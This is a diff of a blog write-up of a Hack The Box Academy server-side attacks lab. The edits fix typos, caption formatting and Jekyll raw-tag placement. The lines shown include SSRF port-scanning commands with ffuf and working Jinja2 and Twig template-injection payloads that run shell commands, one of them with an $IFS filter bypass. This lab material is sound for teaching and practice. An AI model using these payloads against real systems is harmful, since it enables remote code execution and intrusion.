@@ -58,18 +58,18 @@ In this module, we conduct an in-depth technical analysis of server-side attack 
 
 #### Technical Methodology & Exploit Execution:
 
-First lets enter to the website hosted by the target machine:
+First let's enter to the website hosted by the target machine:
 `http://<target-IP>`
 
 
-There is a check-availability functionality, lets inspect the generated HTTP
+There is a check-availability functionality, let's inspect the generated HTTP
 request from that – with burpsuite:
 
 ![Figure 1.1 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/server-side-attacks/p001_01.jpg)
-*_Figure 1.1 — Lab execution and output verification (Page 1)_*
+*Figure 1.1 — Lab execution and output verification (Page 1)*
 
 ![Figure 1.2 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/server-side-attacks/p001_02.jpg)
-*_Figure 1.2 — Lab execution and output verification (Page 1)_*
+*Figure 1.2 — Lab execution and output verification (Page 1)*
 
 
 We can observe that there are 2 request parameters – the date, and
@@ -90,14 +90,14 @@ Now we will run internal port scan to check what services are running locally
 on the web server machine. we will check for port ranges 1 to 10000.
 *note – nmap scan won't work here as we are looking for services that run on
 LOCALHOST on the web-server, not external facing services. *
-First lets create a file 'ports.txt' containing those ports:
+First let's create a file 'ports.txt' containing those ports:
 seq 1 10000 > ports.txt
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/server-side-attacks/p002_01.jpg)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 
-and now lets run the fuff bruteforce for the ports:
+and now let's run the ffuf bruteforce for the ports:
 ```bash
 ffuf -w ./ports.txt -u http://<target-IP>/index.php -X POST
 -H "Content-Type: application/x-www-form-urlencoded" -d
@@ -111,16 +111,16 @@ port – here is an example for port 44444:
 
 
 We can observe that among other ports – port 8000 is running locally on the
-web server – lets use the SSRF to access it:
+web server – let's use the SSRF to access it:
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/server-side-attacks/p003_01.jpg)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/server-side-attacks/p003_02.jpg)
-*_Figure 3.2 — Lab execution and output verification (Page 3)_*
+*Figure 3.2 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.3 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/server-side-attacks/p003_03.jpg)
-*_Figure 3.3 — Lab execution and output verification (Page 3)_*
+*Figure 3.3 — Lab execution and output verification (Page 3)*
 
 
 ### Exploiting SSRF
@@ -148,16 +148,16 @@ ffuf -w /usr/share/seclists/Discovery/Web-Content/raft-small-words.txt -u http:/
 
 There is another page – called 'admin'
 
-Lets use the burpsuite repeater to send a request to
+Let's use the burpsuite repeater to send a request to
 'http://dateserver .htb/admin.php':
 
 We get the flag on the response HTML page.
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/server-side-attacks/p004_01.jpg)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/server-side-attacks/p004_02.jpg)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 
 ### Blind SSRF
@@ -184,7 +184,7 @@ POST -H "Content-Type: application/x-www-form-urlencoded" -d
 And we get the port 5000 is also locally active on the target machine.
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/server-side-attacks/p005_01.jpg)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 
 ### Identifying SSTI
@@ -196,7 +196,7 @@ And we get the port 5000 is also locally active on the target machine.
 
 #### Technical Methodology & Exploit Execution:
 
-First lets enter to the target server website:
+First let's enter to the target server website:
 `http://<Target-IP>:<target-port>`
 
 
@@ -211,23 +211,21 @@ ${7*7}
 It didn't work, so we follow the chart in the section's guide and try the payload:
 {% raw %}
 ```text
-{{7*7}}
+{{7*7}} {% endraw %}
 ```
-{% endraw %}
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/server-side-attacks/p006_01.jpg)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/server-side-attacks/p006_02.jpg)
-*_Figure 6.2 — Lab execution and output verification (Page 6)_*
+*Figure 6.2 — Lab execution and output verification (Page 6)*
 
 
 We get 49, so we need to proceed further and we will enter the payload:
 {% raw %}
 ```text
-{{7*'7'}}
+{{7*'7'}} {% endraw %}
 ```
-{% endraw %}
 
 
 And observe the output – if it's '7777777' -its 'Jinja' , if its '49' – it's Twig:
@@ -238,16 +236,16 @@ As the output is 49 – it's Twig.
 *
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/server-side-attacks/p007_01.jpg)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/server-side-attacks/p007_02.jpg)
-*_Figure 7.2 — Lab execution and output verification (Page 7)_*
+*Figure 7.2 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.3 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/server-side-attacks/p007_03.jpg)
-*_Figure 7.3 — Lab execution and output verification (Page 7)_*
+*Figure 7.3 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.4 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/server-side-attacks/p007_04.png)
-*_Figure 7.4 — Lab execution and output verification (Page 7)_*
+*Figure 7.4 — Lab execution and output verification (Page 7)*
 
 
 ### Exploiting SSTI - Jinja2
@@ -259,7 +257,7 @@ As the output is 49 – it's Twig.
 
 #### Technical Methodology & Exploit Execution:
 
-Lets enter the website in the target server:
+Let's enter the website in the target server:
 `http://<Target-IP>:<target-port>`
 
 
@@ -267,15 +265,14 @@ and exploit Jinja SSTI ('Server-side Template Injection') to obtain RCE to get t
 flag:
 {% raw %}
 ```text
-{{ self.__init__.__globals__.__builtins__.__import__('os').popen('cat flag.txt').read() }}
+{{ self.__init__.__globals__.__builtins__.__import__('os').popen('cat flag.txt').read() }} {% endraw %}
 ```
-{% endraw %}
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/server-side-attacks/p008_01.jpg)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/server-side-attacks/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 
 ### Exploiting SSTI - Twig
@@ -291,18 +288,17 @@ same procedure as Jinja counterpart – except this time we run the
 command:
 {% raw %}
 ```text
-{{ ['cat /flag.txt'] | filter('system') }}
+{{ ['cat /flag.txt'] | filter('system') }} {% endraw %}
 ```
-{% endraw %}
 
 
 →
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/server-side-attacks/p009_01.jpg)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/server-side-attacks/p009_02.jpg)
-*_Figure 9.2 — Lab execution and output verification (Page 9)_*
+*Figure 9.2 — Lab execution and output verification (Page 9)*
 
 
 ### Exploiting SSI Injection
@@ -325,10 +321,10 @@ payload:
 →
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/server-side-attacks/p010_01.jpg)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/server-side-attacks/p010_02.jpg)
-*_Figure 10.2 — Lab execution and output verification (Page 10)_*
+*Figure 10.2 — Lab execution and output verification (Page 10)*
 
 
 ### Exploiting XSLT Injection
@@ -352,19 +348,19 @@ We will enter it the payload:
 /flag.txt')" />
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/server-side-attacks/p011_01.png)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/server-side-attacks/p011_02.png)
-*_Figure 11.2 — Lab execution and output verification (Page 11)_*
+*Figure 11.2 — Lab execution and output verification (Page 11)*
 
 
 →
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/server-side-attacks/p012_01.png)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/server-side-attacks/p012_02.jpg)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 
 ### Capstone: Skills Assessment
@@ -380,17 +376,17 @@ Opening the target website with normal browser:
 
 Reveals nothing of the ordinary, the buttons not working.
 
-Lets open the target server's website with burpsuite, setting the interceptor on:
+Let's open the target server's website with burpsuite, setting the interceptor on:
 
 Upon page load – a POST request is sent, with the parameter 'api' and its value
 a path to some other URL, which has his own parameter 'id' with its own value
 'FusionExpress01'.
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/server-side-attacks/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/server-side-attacks/p013_02.png)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 
 We will now proceed with SSTI attack and set the 'id' value to:
@@ -400,27 +396,25 @@ Using burpsuite repeater:
 Value not changed. Let's proceed with:
 {% raw %}
 ```text
-{{7*7}}
+{{7*7}} {% endraw %}
 ```
-{% endraw %}
 
 Value is now '49', indicating SSTI vulnerability.
 
 We will proceed to determine the SSTI type with the payload:
 {% raw %}
 ```text
-{{7*'7'}}
+{{7*'7'}} {% endraw %}
 ```
-{% endraw %}
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/server-side-attacks/p014_01.jpg)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.2 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/server-side-attacks/p014_02.jpg)
-*_Figure 14.2 — Lab execution and output verification (Page 14)_*
+*Figure 14.2 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.3 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/server-side-attacks/p014_03.jpg)
-*_Figure 14.3 — Lab execution and output verification (Page 14)_*
+*Figure 14.3 — Lab execution and output verification (Page 14)*
 
 
 As the value remains '49' – its twig SSTI.
@@ -430,12 +424,11 @@ and in the command 'cat /flag.txt' – we will replace the space with linux
 'special space' – '$IFS' (the server won't accept spaces, bypass is required):
 {% raw %}
 ```text
-{{['cat${IFS}/flag.txt']|filter('system')}}
+{{['cat${IFS}/flag.txt']|filter('system')}} {% endraw %}
 ```
-{% endraw %}
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/server-side-attacks/p015_01.jpg)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 
 ---
